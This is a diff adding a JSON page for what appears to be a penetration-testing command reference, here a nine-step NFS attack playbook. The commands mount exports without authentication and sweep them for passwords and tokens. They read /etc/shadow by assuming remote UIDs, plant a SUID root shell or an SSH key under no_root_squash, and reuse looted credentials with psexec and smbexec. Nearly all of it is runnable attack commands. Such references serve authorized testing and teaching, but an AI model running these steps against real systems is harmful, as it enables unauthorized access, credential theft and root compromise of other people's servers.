@@ -1,0 +1,476 @@
+{
+ "slug": "nfs",
+ "title": "NFS — Complete Command Reference",
+ "navTitle": "",
+ "icon": "🗂️",
+ "sector": "network",
+ "group": "network",
+ "groupLabel": "Network Services",
+ "kind": "service",
+ "order": 50,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "nfs"
+ ],
+ "description": "NFS is the quiet path to root. Find the export, mount it, read the backups, then turn `no_root_squash` or a numeric UID mismatch into a shell. Every step below starts from an open 111/2049 and assumes you have not authenticated anywhere yet.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "nfs-detect-nfs",
+   "title": "Detect NFS",
+   "rawTitle": "Detect NFS",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "nfs-01",
+     "n": "01",
+     "title": "Confirm the RPC surface",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -Pn -sV -sC -p111,2049 <TARGET_IP>\nrpcinfo -p <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`nfs` and `mountd` in the rpcinfo table, plus the NFS version banner.",
+      "decision": "`mountd` has a dynamic port → Step 02 queries it through rpcbind. Port 111 filtered but 2049 open → try NFSv4 directly in Step 03.",
+      "next": "Step 02.",
+      "mistake": "scanning only TCP 2049. rpcbind and mountd are TCP and UDP; a firewall often allows one and not the other.",
+      "evidence": "the nmap service table and the full `rpcinfo -p` output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "nfs",
+     "tags": [
+      "nfs"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "nfs-02",
+     "n": "02",
+     "title": "List the exports",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "showmount -e <TARGET_IP>\nnmap -p111 --script nfs-showmount,nfs-statfs <TARGET_IP>\nshowmount -a <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "an export list containing `*`, your subnet, or a single host, and the free space reported by `nfs-statfs`.",
+      "decision": "any export you can reach → Step 03. `showmount` empty but 2049 open → mount `<TARGET_IP>:/` and walk the NFSv4 pseudo-root.",
+      "next": "Step 03.",
+      "mistake": "treating `showmount -a` as proof of who is connected. It is built from the server's stale `rmtab`.",
+      "evidence": "the export list with its client allow-list."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "nfs",
+     "tags": [
+      "nfs"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "nfs-anonymous-access",
+   "title": "Anonymous access",
+   "rawTitle": "Anonymous access",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "nfs-03",
+     "n": "03",
+     "title": "Mount an export",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo apt install nfs-common\nsudo mkdir -p /mnt/nfs\nsudo mount -t nfs <TARGET_IP>:/<SHARE_NAME> /mnt/nfs -o nolock\nsudo mount -t nfs -o vers=3,nolock <TARGET_IP>:/<SHARE_NAME> /mnt/nfs\nsudo mount -t nfs -o vers=3,nolock,proto=tcp,port=2049,mountport=20048 <TARGET_IP>:/<SHARE_NAME> /mnt/nfs\nfindmnt /mnt/nfs"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a mounted filesystem and `findmnt` showing the source and options.",
+      "decision": "mount succeeds → Step 04. `Connection refused` or a hang → force v3 with `nolock`, then try the explicit `port=`/`mountport=` form.",
+      "next": "Step 04.",
+      "mistake": "omitting `nolock` on lab servers whose lock daemon is filtered; the mount then hangs instead of failing.",
+      "evidence": "the mount command and the `findmnt` line showing the effective options."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "nfs",
+     "tags": [
+      "nfs"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "nfs-04",
+     "n": "04",
+     "title": "Sweep the mount for credentials",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ls -laR /mnt/nfs | head -200\nfind /mnt/nfs -type f \\( -name \"*.sh\" -o -name \"*.conf\" -o -name \"*.env\" -o -name \"*.bak\" -o -name \"*.sql\" \\) -ls\ngrep -RIniE \"pass(word)?|secret|api[_-]?key|token\" /mnt/nfs\ngrep -rEIn \"user(name)?[:=]|pass(word)?[:=]|DB_\" /mnt/nfs\nrsync -rt --no-perms /mnt/nfs/ /tmp/nfs_loot/"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "application configs, database dumps, private keys, and backup archives.",
+      "decision": "a credential appears → Step 09. No credential but `/etc` or `/` is exported → Step 05.",
+      "next": "Step 05 or Step 09.",
+      "mistake": "using `rsync -a` as a non-root user; the ownership preservation floods the output with permission errors.",
+      "evidence": "the path of every interesting file and the matching line, with the secret redacted."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "nfs",
+     "tags": [
+      "nfs"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "nfs-enumerate",
+   "title": "Enumerate",
+   "rawTitle": "Enumerate",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "nfs-05",
+     "n": "05",
+     "title": "Read the server's own files",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "cat /mnt/nfs/etc/exports\ncat /mnt/nfs/etc/passwd\nstat -c '%u %g %n' /mnt/nfs/etc/shadow"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`no_root_squash`, `insecure`, broad client ranges, and local accounts with a usable UID.",
+      "decision": "`no_root_squash` present → Step 07. Only `root_squash` → Step 06 still works for any file owned by a non-root UID.",
+      "next": "Step 06 or Step 07.",
+      "mistake": "assuming `/etc/exports` is readable. It is only visible when `/` or `/etc` is exported.",
+      "evidence": "the export options quoted exactly, and the UID/GID of any file you can read."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "nfs",
+     "tags": [
+      "nfs"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "nfs-06",
+     "n": "06",
+     "title": "Assume a remote UID",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "id\nls -ln /mnt/nfs\nstat -c '%u %g %n' /mnt/nfs/etc/shadow\nsudo -u '#1001' cat /mnt/nfs/etc/shadow\nsudo -u '#1001' cp /mnt/nfs/backup.tar /tmp/backup.tar\nsudo useradd -u 1001 -M -s /bin/bash nfsuser\nsudo -u nfsuser cat /mnt/nfs/etc/shadow"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "numeric owners that do not exist in your local passwd file, and a file that opens once you send that UID.",
+      "decision": "`sudo -u '#UID'` works → read or copy the protected file. Sudo refuses → create the local account with the same UID.",
+      "next": "Step 09 with anything you recover.",
+      "mistake": "trying `sudo cat` first. With default `root_squash`, root is mapped to `nobody` and the read fails.",
+      "evidence": "the file owner, the UID you assumed, and the recovered content."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "nfs",
+     "tags": [
+      "nfs"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "nfs-exploit",
+   "title": "Exploit",
+   "rawTitle": "Exploit",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "nfs-07",
+     "n": "07",
+     "title": "Test for no_root_squash",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo touch /mnt/nfs/.wtest\nstat -c '%u %g' /mnt/nfs/.wtest"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`0 0` on the test file. `65534 65534` means root was squashed.",
+      "decision": "`0 0` → Step 08. Squashed → return to Step 06 and attack a non-root UID instead.",
+      "next": "Step 08.",
+      "mistake": "assuming write access means SUID works. The target must also mount the export without `nosuid`.",
+      "evidence": "the `stat` output that proves the root mapping."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "nfs",
+     "tags": [
+      "nfs"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "nfs-08",
+     "n": "08",
+     "title": "Plant a root-owned payload",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo cp /bin/bash /mnt/nfs/rootbash\nsudo chmod +s /mnt/nfs/rootbash\nls -l /mnt/nfs/rootbash\nsudo mkdir -p /mnt/nfs/root/.ssh\nsudo tee /mnt/nfs/root/.ssh/authorized_keys < ~/.ssh/id_rsa.pub"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`-rwsr-xr-x root root` on the planted binary, or a writable `/root/.ssh`.",
+      "decision": "SUID bit survives → run it on the target with `/mnt/nfs/rootbash -p`. `nosuid` strips the bit → use the SSH key path instead.",
+      "next": "confirm `id` on the target, then capture proof.",
+      "mistake": "planting the payload before confirming `no_root_squash`; under `root_squash` the file is owned by `nobody` and never executes as root.",
+      "evidence": "the file listing and the `id` output from the target."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "nfs",
+     "tags": [
+      "nfs"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "nfs-09",
+     "n": "09",
+     "title": "Reuse credentials you found",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc smb <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' --local-auth\nimpacket-psexec <USERNAME>:'<PASSWORD>'@<TARGET_IP>\nimpacket-smbexec <USERNAME>:'<PASSWORD>'@<TARGET_IP>\nssh <USERNAME>@<TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`Pwn3d!` from NetExec, or a successful SSH login as a local account.",
+      "decision": "local admin over SMB → psexec or smbexec. SSH works → enumerate as that user and escalate locally.",
+      "next": "the Linux PrivEsc page.",
+      "mistake": "testing the credential only against SSH. Backups frequently contain Windows or database accounts that work elsewhere.",
+      "evidence": "the service, account, and result for each reuse attempt."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "nfs",
+     "tags": [
+      "nfs"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "nfs-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "2049 open",
+       "`showmount -e` (Step 02)",
+       "Assume credentials are required"
+      ],
+      [
+       "Export allowed to `*`",
+       "Mount it (Step 03)",
+       "Skip NFS because SMB was enumerated"
+      ],
+      [
+       "`/etc/exports` readable",
+       "Read the options (Step 05)",
+       "Guess whether root is squashed"
+      ],
+      [
+       "`no_root_squash`",
+       "Plant a SUID shell (Steps 07-08)",
+       "Forget the target may mount `nosuid`"
+      ],
+      [
+       "`root_squash` only",
+       "Assume a numeric UID (Step 06)",
+       "Run `sudo cat` and give up"
+      ],
+      [
+       "Credentials in a backup",
+       "Validate them (Step 09)",
+       "Keep cracking a hash you do not need"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "nfs-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`showmount: RPC: Port mapper failure`",
+       "111 or 2049 filtered",
+       "Retry from the pivot, or use NFSv4 on 2049"
+      ],
+      [
+       "`mount` hangs",
+       "Version or lock-daemon mismatch",
+       "`-o vers=3,nolock`"
+      ],
+      [
+       "`mount: permission denied`",
+       "Client not in the export allow-list",
+       "Try from the allowed host or the pivot"
+      ],
+      [
+       "Files unreadable as root",
+       "`root_squash`",
+       "Use `sudo -u '#UID'` (Step 06)"
+      ],
+      [
+       "SUID bit disappears",
+       "Export mounted `nosuid`",
+       "Use the SSH-key path in Step 08"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "nfs-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The export list and the exact mount command that succeeded.",
+      "The export options, especially `no_root_squash`, `insecure`, and the client range.",
+      "The UID/GID that let you read a protected file.",
+      "The `id` output that proves root on the target."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "nfs-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`man 5 exports`, `man 5 nfs`, `man showmount`.",
+      "HackTricks, NFS pentesting:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "nfs-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and re-checked against the local `showmount` and `rpcinfo` help output. No target was contacted, so every step is **Documented**. The SUID and UID-bypass steps are environment dependent by nature: they only apply when the export options allow them."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 9,
+ "commandCount": 9
+}
